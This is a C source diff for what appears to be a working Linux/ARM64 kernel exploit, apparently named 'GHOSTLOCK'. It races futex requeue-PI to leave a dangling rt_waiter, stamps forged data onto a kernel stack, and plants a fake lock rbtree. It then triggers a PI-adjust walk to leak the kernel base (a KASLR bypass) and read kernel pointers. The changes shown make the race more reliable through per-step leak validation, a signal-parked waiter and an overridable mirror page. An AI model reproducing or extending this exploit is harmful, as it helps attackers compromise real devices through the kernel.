@@ -87,6 +87,9 @@ static atomic_int slide_fire_idx;
  * fires panicked from mid-copy torn reads — those panics carry no
  * information about the slide hypothesis under test). */
 static atomic_int slide_stamp_hold;
+/* Halt channel: the waiter blocks here after its last stamp so the stamped
+ * region sits ABOVE the current SP for as long as the consumer needs. */
+static int slide_halt_pipe[2] = {-1, -1};
 /* Set by the stamper once it observes hold: the consumer waits for it so
  * the freeze->fire gap is microseconds. The stamped region sits on the
  * waiter's kernel stack and any EL0 IRQ entry frame lands there too; a 2ms
@@ -585,17 +588,22 @@ static uint64_t slide_chain_addr(void) {
   }
 }
 
-static uint64_t slide_chain_last;
-static int slide_chain_last_valid, slide_chain_retry;
+static uint64_t slide_chain_last_by_step[16];
+static int slide_chain_last_valid_by_step[16], slide_chain_retry;
 
 /* A missed fire leaves the data slot on the previous target, and a fire
- * whose stamp landed on a stale frame serves zeros; neither is a usable
- * kernel pointer. Reject and retry the same step. */
+ * whose stamp landed on a stale frame serves zeros. Poisoners:
+ *   - pointer steps (0,2,4..9) must return a canonical kernel VA;
+ *   - comm steps (1,3) legitimately return small ASCII qwords, so they
+ *     only reject an exact repeat of the same step's previous value.
+ * A repeat at any step means the fire did not update the slot. */
 static int slide_chain_bad(uint64_t v, int step) {
-  if (v < 0xffffff8000000000ULL)
+  if (step != 1 && step != 3 && v < 0xffffff8000000000ULL)
     return 1;
-  if (slide_chain_last_valid && v == slide_chain_last && step != 1 &&
-      step != 3)
+  if ((step == 1 || step == 3) && v >= 0xffffff8000000000ULL)
+    return 1; /* a comm qword is ASCII, never a kernel pointer */
+  if (step < 16 && slide_chain_last_valid_by_step[step] &&
+      v == slide_chain_last_by_step[step])
     return 1;
   return 0;
 }
@@ -616,8 +624,10 @@ static void slide_chain_feed(uint64_t v) {
     return;
   }
   slide_chain_retry = 0;
-  slide_chain_last = v;
-  slide_chain_last_valid = 1;
+  if (step < 16) {
+    slide_chain_last_by_step[step] = v;
+    slide_chain_last_valid_by_step[step] = 1;
+  }
   switch (step) {
   case 0:
     slide_chain_node = v;
@@ -719,6 +729,18 @@ static void slide_stamp_build(int k) {
   uint64_t bootid_data = SLIDE_RANDOM_BOOT_ID_DATA_IMAGE + sweep;
   uint64_t mirror = SLIDE_MIRROR_LOCK_IMAGE + slide_slide +
                    0x1000ULL * (uint64_t)(atomic_load(&slide_fire_idx) & 511);
+  {
+    /* GHOSTLOCK_MIRROR=<hex VA>: use a page whose zeroedness was verified
+     * with a prior single-fire read on this boot. The compiled-in .bss gap
+     * page is NOT reliably zero (read back 0xffffffff00000000 on device),
+     * and rb_insert_color_cached faults when the fake lock's tree root is
+     * garbage. */
+    const char *mv = getenv("GHOSTLOCK_MIRROR");
+    if (mv) {
+      uint64_t base = (uint64_t)strtoull(mv, NULL, 16);
+      mirror = base + 0x1000ULL * (uint64_t)(atomic_load(&slide_fire_idx) & 511);
+    }
+  }
   /* The fake lock page becomes a live rbtree during the walk (step [7]
    * enqueues the waiter into it). W2's *(P+8)=C and step [9]'s
    * wake_up_process(waiter->task) must therefore NOT alias that page:
@@ -931,6 +953,9 @@ static void slide_stamp_prepare(void) {
           (unsigned long long)(SLIDE_INIT_TASK_IMAGE + slide_slide),
           (unsigned long long)(SLIDE_MIRROR_LOCK_IMAGE + slide_slide));
 
+  if (slide_halt_pipe[0] < 0 && pipe(slide_halt_pipe) != 0) {
+    pr_error("slide halt pipe failed errno=%d\n", errno);
+  }
   slide_stamp_fd = socket(AF_INET, SOCK_DGRAM, 0);
   if (slide_stamp_fd < 0) {
     pr_error("slide stamp socket failed errno=%d\n", errno);
@@ -969,8 +994,18 @@ static void slide_stamp_halt(void) {
     atomic_store(&slide_consume_last_sched_ret, (int)r);
     atomic_store(&slide_consume_last_sched_errno, errno);
   }
-  while (atomic_load(&slide_stamp_hold)) {
-    __asm__ volatile("yield" ::: "memory");
+  /* Spin in EL0, not in a syscall: every blocking syscall tried so far
+   * (read on a pipe, pause) pushes frames into [SP0-0x1f0, SP0-0x198)
+   * and destroys the plant before the consumer can walk it. The spin
+   * keeps the last stamp intact as long as no IRQ lands during the gap;
+   * the consumer fires immediately after the flag. */
+  if (getenv("GHOSTLOCK_PARK")) {
+    while (pause() < 0 && errno == EINTR) {
+    }
+  } else {
+    while (atomic_load(&slide_stamp_hold)) {
+      __asm__ volatile("yield" ::: "memory");
+    }
   }
   atomic_store(&slide_stamp_halted, 0);
 }
@@ -1113,6 +1148,7 @@ void *slide_consumer_thread(void *arg __attribute__((unused))) {
           }
           __asm__ volatile("yield" ::: "memory");
         }
+
       }
       if (getenv("GHOSTLOCK_NOFIRE")) {
         /* Trace-only mode: keep the stamped waiter alive and never walk
@@ -1219,6 +1255,12 @@ void *slide_consumer_thread(void *arg __attribute__((unused))) {
        * post-fire panics). The waiter thread spins in userspace instead. */
       if (stext && !getenv("GHOSTLOCK_KEEPGOING") && !slide_chain_active) {
         break;
+      }
+      /* release the parked waiter: clear hold first so it resumes the
+       * stamp loop instead of halting again, then wake its pause() */
+      atomic_store(&slide_stamp_hold, 0);
+      if (tid > 0) {
+        (void)syscall(SYS_tgkill, getpid(), tid, SIGUSR1);
       }
       usleep(20000);
     chain_next_fire:;
@@ -1473,6 +1515,23 @@ uint64_t slide_read_stext(void) {
              (unsigned long long)leaked_hi);
   return 0;
 }
+static void slide_noop_signal(int sig) { (void)sig; }
+
+/* Block everything except SIGUSR1 so the parked waiter is woken only by the
+ * consumer's tgkill and no unrelated signal (SIGCHLD from the race child)
+ * shortens or breaks the park. */
+static void slide_signal_setup(void) {
+  struct sigaction sa;
+  memset(&sa, 0, sizeof(sa));
+  sa.sa_handler = slide_noop_signal;
+  sigemptyset(&sa.sa_mask);
+  sigaction(SIGUSR1, &sa, NULL);
+  sigset_t all;
+  sigfillset(&all);
+  sigdelset(&all, SIGUSR1);
+  pthread_sigmask(SIG_SETMASK, &all, NULL);
+}
+
 /* Runs the requeue race in the CHILD process; the waiter thread stamps
  * the dangling rt_waiter, parks syscall-free, and the consumer's
  * sched_setattr triggers the PI-adjust walk that erases the stamped
@@ -1481,6 +1540,7 @@ uint64_t slide_read_stext(void) {
 void slide_child_leak_stext(void) {
   /* Distinct comm so the read chain only matches the parent task. */
   prctl(PR_SET_NAME, "glxchild", 0, 0, 0);
+  slide_signal_setup();
   pthread_t waiter;
   pthread_t owner;
   pthread_t consumer;
